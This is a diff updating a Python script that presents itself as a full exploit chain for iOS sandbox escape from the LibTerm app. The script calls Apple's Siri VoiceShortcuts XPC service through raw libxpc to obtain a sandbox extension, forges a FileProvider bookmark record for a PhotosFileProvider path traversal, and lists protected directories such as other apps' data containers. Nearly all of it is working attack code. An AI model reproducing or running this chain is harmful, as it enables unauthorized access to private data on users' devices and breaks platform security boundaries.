@@ -1,19 +1,18 @@
 #!/usr/bin/env python3
-# hotd0g full chain for iOS / LibTerm (Python ctypes + ObjC runtime).
-#   NSXPCConnection -> VCVoiceShortcutManagerXPCInterface
-#   -> resolveBookmarkData:completion: (hd_grant)
-#   -> iCloud Drive carrier bookmark -> forge FileProvider id record 0x2070
-#   -> PhotosFileProvider path traversal -> consume scope -> listdir
+# hotd0g full chain for iOS / LibTerm.
+# v1.3: no NSXPCConnection + block (ctypes callbacks crash on iOS W^X).
+# Uses raw libxpc send_message_with_reply_sync + NSXPCEncoder/NSXPCDecoder.
+# Chain: encode NSInvocation -> raw XPC request -> decode reply NSInvocation
+#        -> hd_grant -> iCloud carrier -> forge 0x2070 -> Photos traversal.
 # Usage:  python3 hotd0g_full.py --version
 #         python3 hotd0g_full.py [target]
-# Default target: /private/var/mobile/Containers/Data/Application
 
 import ctypes
 import os
 import sys
 import threading
 
-VERSION = "1.1"
+VERSION = "1.3"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
@@ -82,58 +81,154 @@ log("[*] VCVoiceShortcutManagerXPCInterface protocol:", hex(proto) if proto else
 if not proto:
     sys.exit("[!] protocol not found - VoiceShortcuts/WorkflowKit did not load")
 
-NSXPCConnection = objc.objc_getClass(b"NSXPCConnection")
 NSXPCInterface = objc.objc_getClass(b"NSXPCInterface")
+NSXPCEncoder = objc.objc_getClass(b"NSXPCEncoder")
+NSXPCDecoder = objc.objc_getClass(b"NSXPCDecoder")
+NSMethodSignature = objc.objc_getClass(b"NSMethodSignature")
+NSInvocation = objc.objc_getClass(b"NSInvocation")
 NSURL = objc.objc_getClass(b"NSURL")
-log("[*] NSXPCConnection:", hex(NSXPCConnection or 0), " NSXPCInterface:", hex(NSXPCInterface or 0))
+NSData = objc.objc_getClass(b"NSData")
+log("[*] classes: NSXPCInterface=%s NSXPCEncoder=%s NSXPCDecoder=%s" % (
+    hex(NSXPCInterface or 0), hex(NSXPCEncoder or 0), hex(NSXPCDecoder or 0)))
+if not NSXPCEncoder or not NSXPCDecoder:
+    sys.exit("[!] private NSXPCEncoder/NSXPCDecoder missing")
 
-# ---------- NSXPCConnection ----------
-conn = msg(NSXPCConnection, "alloc", c_void)
-conn = msg(conn, "initWithMachServiceName:options:", c_void,
-           [c_void, ctypes.c_uint64],
-           nsstr("com.apple.siri.VoiceShortcuts.xpc"), 0)
-log("[*] conn:", hex(conn or 0))
-if not conn:
-    sys.exit("[!] initWithMachServiceName returned nil")
 iface = msg(NSXPCInterface, "interfaceWithProtocol:", c_void, [c_void], proto)
 log("[*] interface:", hex(iface or 0))
-msg(conn, "setRemoteObjectInterface:", None, [c_void], iface)
-msg(conn, "resume", None)
-proxy = msg(conn, "remoteObjectProxy", c_void)
-log("[*] proxy:", hex(proxy or 0))
-if not proxy:
-    sys.exit("[!] remoteObjectProxy is nil")
+if not iface:
+    sys.exit("[!] interfaceWithProtocol is nil")
 
-# ---------- hand-built ObjC block (global block, BLOCK_HAS_SIGNATURE) ----------
+# ---------- raw libxpc connection (no NSXPCConnection, no Python block) ----------
+libxpc = None
+for cand in (None, "/usr/lib/system/libxpc.dylib", "/usr/lib/libxpc.dylib"):
+    try:
+        L = ctypes.CDLL(cand) if cand else ctypes.CDLL(None)
+        L.xpc_dictionary_create
+        libxpc = L
+        break
+    except (OSError, AttributeError):
+        pass
+if not libxpc:
+    sys.exit("[!] libxpc not loadable")
+log("[*] libxpc loaded")
+
+libxpc.xpc_dictionary_create.restype = c_void
+libxpc.xpc_dictionary_create.argtypes = [c_void, c_void, ctypes.c_size_t]
+libxpc.xpc_dictionary_set_uint64.restype = None
+libxpc.xpc_dictionary_set_uint64.argtypes = [c_void, ctypes.c_char_p, ctypes.c_uint64]
+libxpc.xpc_dictionary_set_string.restype = None
+libxpc.xpc_dictionary_set_string.argtypes = [c_void, ctypes.c_char_p, ctypes.c_char_p]
+libxpc.xpc_dictionary_get_value.restype = c_void
+libxpc.xpc_dictionary_get_value.argtypes = [c_void, ctypes.c_char_p]
+libxpc.xpc_connection_create_mach_service.restype = c_void
+libxpc.xpc_connection_create_mach_service.argtypes = [ctypes.c_char_p, c_void, ctypes.c_uint64]
+libxpc.xpc_connection_set_event_handler.argtypes = [c_void, c_void]
+libxpc.xpc_connection_resume.argtypes = [c_void]
+libxpc.xpc_connection_send_message_with_reply_sync.restype = c_void
+libxpc.xpc_connection_send_message_with_reply_sync.argtypes = [c_void, c_void]
+libxpc.xpc_copy_description.restype = ctypes.c_char_p
+libxpc.xpc_copy_description.argtypes = [c_void]
+
+# no-op event handler block: invoke = _Block_release, which is a no-op on a global block
 LS = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
-LS._Block_signature.restype = ctypes.c_char_p
-LS._Block_signature.argtypes = [c_void]
+LS._Block_release.argtypes = [c_void]
+LS._Block_release.restype = None
+_hsig = ctypes.create_string_buffer(b"v16@?0@8\0")
+_hdesc = ctypes.create_string_buffer(32)
+ctypes.c_ulong.from_buffer(_hdesc, 0).value = 0
+ctypes.c_ulong.from_buffer(_hdesc, 8).value = 32
+ctypes.c_void_p.from_buffer(_hdesc, 16).value = ctypes.addressof(_hsig)
+ctypes.c_void_p.from_buffer(_hdesc, 24).value = 0
+_hblk = ctypes.create_string_buffer(32)
+ctypes.c_void_p.from_buffer(_hblk, 0).value = ctypes.addressof(
+    ctypes.c_char.in_dll(LS, "_NSConcreteGlobalBlock"))
+ctypes.c_int32.from_buffer(_hblk, 8).value = (1 << 28) | (1 << 30)
+ctypes.c_void_p.from_buffer(_hblk, 16).value = ctypes.cast(LS._Block_release, c_void).value
+ctypes.c_void_p.from_buffer(_hblk, 24).value = ctypes.addressof(_hdesc)
+
+conn = libxpc.xpc_connection_create_mach_service(b"com.apple.siri.VoiceShortcuts.xpc", None, 0)
+log("[*] xpc conn:", hex(conn or 0))
+if not conn:
+    sys.exit("[!] xpc_connection_create_mach_service returned NULL")
+libxpc.xpc_connection_set_event_handler(conn, ctypes.addressof(_hblk))
+libxpc.xpc_connection_resume(conn)
+log("[*] xpc connection resumed (native handler block)")
+
 _keep = []
+_seq = 0
 
 
-def make_block(sigstr, cbtype, fn):
-    cb = cbtype(fn)
-    sig = ctypes.create_string_buffer(sigstr.encode() + b"\0")
-    desc = ctypes.create_string_buffer(32)
-    ctypes.c_ulong.from_buffer(desc, 0).value = 0            # reserved
-    ctypes.c_ulong.from_buffer(desc, 8).value = 32           # size of Block_layout
-    ctypes.c_void_p.from_buffer(desc, 16).value = ctypes.addressof(sig)  # signature
-    ctypes.c_void_p.from_buffer(desc, 24).value = 0          # layout
-    blk = ctypes.create_string_buffer(32)
-    ctypes.c_void_p.from_buffer(blk, 0).value = ctypes.addressof(
-        ctypes.c_char.in_dll(LS, "_NSConcreteGlobalBlock"))  # isa
-    ctypes.c_int32.from_buffer(blk, 8).value = (1 << 28) | (1 << 30)  # GLOBAL | HAS_SIGNATURE
-    ctypes.c_void_p.from_buffer(blk, 16).value = ctypes.cast(cb, c_void).value  # invoke
-    ctypes.c_void_p.from_buffer(blk, 24).value = ctypes.addressof(desc)  # descriptor
-    _keep.extend([cb, sig, desc, blk])
-    log("    block:", sigstr, " signature check:", LS._Block_signature(ctypes.addressof(blk)))
-    return ctypes.addressof(blk)
+def rpc(selector, method_types, arg_objs, replysig, timeout=15):
+    """Encode an NSInvocation with NSXPCEncoder, send it over raw libxpc,
+    get the reply synchronously, decode with NSXPCDecoder.
+    arg_objs: list of object pointers for the explicit arguments (None -> nil).
+    Returns the NSInvocation's argument array [block, arg1, ...] (pointers)."""
+    global _seq
+    ms = msg(NSMethodSignature, "signatureWithObjCTypes:", c_void,
+             [ctypes.c_char_p], method_types.encode())
+    inv = msg(NSInvocation, "invocationWithMethodSignature:", c_void, [c_void], ms)
+    msg(inv, "setSelector:", None, [c_void], objc.sel_registerName(selector.encode()))
+    for i, ob in enumerate(arg_objs):
+        v = ctypes.c_void_p(ob or 0)
+        msg(inv, "setArgument:atIndex:", None,
+            [ctypes.POINTER(c_void), ctypes.c_ulong], ctypes.byref(v), i + 2)
+
+    enc = msg(NSXPCEncoder, "alloc", c_void)
+    enc = msg(enc, "init", c_void)
+    req = libxpc.xpc_dictionary_create(None, None, 0)
+    msg(enc, "_encodeInvocation:isReply:into:", None,
+        [c_void, ctypes.c_bool, c_void], inv, False, req)
+
+    _seq += 1
+    libxpc.xpc_dictionary_set_uint64(req, b"proxynum", 1)
+    libxpc.xpc_dictionary_set_uint64(req, b"f", 33)          # Required | ExpectsReply
+    libxpc.xpc_dictionary_set_uint64(req, b"sequence", _seq)
+    libxpc.xpc_dictionary_set_string(req, b"replysig", replysig.encode())
+    log("[rpc] %s seq=%d (raw xpc)" % (selector, _seq))
+
+    tid = {"timer": None}
+
+    def killed():
+        log("[-] RPC TIMEOUT after %ss, exiting" % timeout)
+        os._exit(98)
+
+    tid["timer"] = threading.Timer(timeout, killed)
+    tid["timer"].daemon = True
+    tid["timer"].start()
+    rep = libxpc.xpc_connection_send_message_with_reply_sync(conn, req)
+    tid["timer"].cancel()
+
+    if not rep:
+        log("[-] rpc: null reply")
+        return None
+    root = libxpc.xpc_dictionary_get_value(rep, b"root")
+    if not root:
+        log("[-] rpc: reply has no root:", libxpc.xpc_copy_description(rep)[:500])
+        return None
+
+    dec = msg(NSXPCDecoder, "alloc", c_void)
+    dec = msg(dec, "initWithInterface:", c_void, [c_void], iface)
+    invr = msg(dec, "_decodeReplyFromXPCObject:forSelector:", c_void, [c_void, c_void],
+               rep, objc.sel_registerName(selector.encode()))
+    if not invr:
+        log("[-] rpc: NSXPCDecoder returned nil")
+        return None
+
+    ms2 = msg(invr, "methodSignature", c_void)
+    n = msg(ms2, "numberOfArguments", ctypes.c_ulong)
+    args_list = []
+    for i in range(n):
+        v = ctypes.c_void_p(0)
+        msg(invr, "getArgument:atIndex:", None,
+            [ctypes.POINTER(c_void), ctypes.c_ulong], ctypes.byref(v), i)
+        args_list.append(v.value or 0)
+        if v.value:
+            objc.objc_retain(v.value)
+    return args_list
 
 
-
+# ---------- bookmark data helpers (ported from Hotd0gShim.m) ----------
 import struct
-
-# ================= bookmark data helpers (ported from Hotd0gShim.m) =================
 
 U32MAX = 0xffffffff
 
@@ -163,7 +258,6 @@ def bm_key_offset(bm, hdr, key):
 
 
 def bm_record(bm, key):
-    """Return (type, bytes) for a TOC key, or None."""
     hdr = u32(bm, 12)
     off = bm_key_offset(bm, hdr, key)
     if off == U32MAX:
@@ -187,7 +281,6 @@ def bm_append(body, ty, data):
 
 
 def bm_rebuild(bm, key, newrec, newtype):
-    """Port of RebuildWithKey(): replace the record a TOC key points at."""
     hdr = u32(bm, 12)
     if hdr < 16 or hdr > len(bm):
         raise ValueError("bad bookmark header")
@@ -259,10 +352,7 @@ def bm_rebuild(bm, key, newrec, newtype):
     return bytes(out)
 
 
-# ================= NSData / NSURL helpers =================
-
-NSData = objc.objc_getClass(b"NSData")
-
+# ---------- NSData / NSURL helpers ----------
 
 def nsdata_bytes(d):
     n = msg(d, "length", ctypes.c_ulong)
@@ -294,29 +384,14 @@ def bookmark_for(path):
     return bm
 
 
-# ================= resolveBookmarkData:completion: =================
-
-_resolve_sig = 'v32@?0@"FPSandboxingURLWrapper"8@"NSData"16@"NSError"24'
-
-
-def resolve_bm(bm, timeout=10):
-    ev = threading.Event()
-    st = {}
-    CB = ctypes.CFUNCTYPE(None, c_void, c_void, c_void, c_void)
-
-    @CB
-    def cb(block, wrapper, bookmark, error):
-        st["wrapper"] = objc.objc_retain(wrapper) if wrapper else 0
-        st["bookmark"] = objc.objc_retain(bookmark) if bookmark else 0
-        st["error"] = objc.objc_retain(error) if error else 0
-        ev.set()
-
-    blk = make_block(_resolve_sig, CB, cb)
-    msg(proxy, "resolveBookmarkData:completion:", None, [c_void, c_void], bm, blk)
-    if not ev.wait(timeout):
-        log("[-] resolveBookmarkData: NO CALLBACK within %ss" % timeout)
+def do_resolve(bm):
+    args = rpc("resolveBookmarkData:completion:", "v32@0:8@16@?24", [bm, None],
+               'v32@?0@"FPSandboxingURLWrapper"8@"NSData"16@"NSError"24')
+    if not args:
         return None
-    return st
+    return {"wrapper": args[1] if len(args) > 1 else 0,
+            "bookmark": args[2] if len(args) > 2 else 0,
+            "error": args[3] if len(args) > 3 else 0}
 
 
 def wrapper_scope(w):
@@ -350,29 +425,20 @@ def consume(scope):
     return h
 
 
-# ================= phase 1: control =================
-
-ev1 = threading.Event()
-CB1 = ctypes.CFUNCTYPE(None, c_void, c_void, c_void)
-
-
-@CB1
-def got_shortcuts(block, arr, err):
-    log("[callback] getVoiceShortcuts -> count=%s error=%s" % (
-        msg(arr, "count", ctypes.c_ulong) if arr else None, err_text(err)))
-    ev1.set()
-
-
-blk1 = make_block('v24@?0@"NSArray"8@"NSError"16', CB1, got_shortcuts)
-log("[*] control getVoiceShortcutsWithCompletion: ...")
-msg(proxy, "getVoiceShortcutsWithCompletion:", None, [c_void], blk1)
-if ev1.wait(10):
-    log("[+] control callback received")
+# ================= phase 1: control getVoiceShortcutsWithCompletion: =================
+log("\n===== STAGE 1: control getVoiceShortcutsWithCompletion: =====")
+args = rpc("getVoiceShortcutsWithCompletion:", "v24@0:8@?16", [None],
+           'v24@?0@"NSArray"8@"NSError"16')
+if args:
+    arr = args[1] if len(args) > 1 else 0
+    er = args[2] if len(args) > 2 else 0
+    log("[+] control reply args:", len(args), "count=",
+        msg(arr, "count", ctypes.c_ulong) if arr else None, "error=", err_text(er))
 else:
-    log("[-] control: no callback in 10s (continuing anyway)")
+    log("[-] control: no decoded reply")
+    sys.exit(0)
 
 # ================= phase 2: hd_grant -> Mobile Documents =================
-
 base = "/private/var/mobile/Library/Mobile Documents"
 log("\n===== STAGE 2: hd_grant(Mobile Documents) =====")
 log("before: exists=%s readable=%s listable=%s" % (
@@ -380,12 +446,13 @@ log("before: exists=%s readable=%s listable=%s" % (
 
 bm_base = bookmark_for(base)
 if bm_base:
-    st = resolve_bm(bm_base)
+    st = do_resolve(bm_base)
     if st:
         w = st.get("wrapper", 0)
         if w:
             sc, resolved = wrapper_scope(w)
-            log("[*] wrapper url:", resolved, " scope len:", msg(sc, "length", ctypes.c_ulong) if sc else 0)
+            log("[*] wrapper url:", resolved, " scope len:",
+                msg(sc, "length", ctypes.c_ulong) if sc else 0)
             consume(sc)
         else:
             log("[-] wrapper nil; error:", err_text(st.get("error", 0)))
@@ -398,7 +465,6 @@ else:
     log("[-] no bookmark for base path")
 
 # ================= phase 3: carrier bookmark -> fp identifier =================
-
 carrier_path = base + "/com~apple~CloudDocs"
 log("\n===== STAGE 3: carrier bookmark =====")
 log("carrier exists:", os.path.exists(carrier_path))
@@ -421,7 +487,6 @@ domain = parts[3]
 log("[*] blob length:", len(blob), " domain:", domain)
 
 # ================= phase 4: forge PhotosFileProvider traversal =================
-
 TARGET = sys.argv[1] if len(sys.argv) > 1 else "/private/var/mobile/Containers/Data/Application"
 MEDIA = "/private/var/mobile/Media"
 CONT = "/private/var/mobile/Containers"
@@ -440,9 +505,9 @@ forged = bm_rebuild(cbytes, 0x2070, newfpid.encode("utf-8"), 0x0101)
 log("[*] forged bookmark:", len(forged), "bytes")
 fbm = nsdata_from_bytes(forged)
 
-st2 = resolve_bm(fbm)
+st2 = do_resolve(fbm)
 if not st2:
-    sys.exit("[-] no callback")
+    sys.exit("[-] no reply")
 w2 = st2.get("wrapper", 0)
 if not w2:
     log("[-] forged resolve: wrapper nil; error:", err_text(st2.get("error", 0)))
